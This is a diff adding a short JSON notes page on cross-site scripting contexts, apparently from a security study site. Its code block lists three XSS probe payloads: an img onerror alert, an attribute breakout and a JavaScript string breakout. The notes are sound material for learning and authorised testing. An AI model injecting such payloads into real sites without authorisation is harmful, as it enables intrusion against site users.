@@ -1,0 +1,21 @@
+{
+  "slug": "xss-notes",
+  "branch": "web",
+  "title": "Cross Site Scripting (XSS) Context Notes",
+  "date": "2026-12-07",
+  "readTime": "3 min",
+  "tags": ["web", "xss"],
+  "summary": "Context-aware payloads across HTML body, attributes, JS strings, and DOM sinks.",
+  "blocks": [
+    {
+      "type": "p",
+      "text": "Payload selection depends on the exact reflection context and character sanitization applied before rendering."
+    },
+    {
+      "type": "code",
+      "title": "Common Context Probes",
+      "lang": "text",
+      "code": "<!-- HTML Body -->\n<img src=x onerror=alert(document.domain)>\n\n<!-- Attribute Breakout -->\n\" autofocus onfocus=alert(1) x=\"\n\n<!-- JS String Breakout -->\n';alert(1);//"
+    }
+  ]
+}
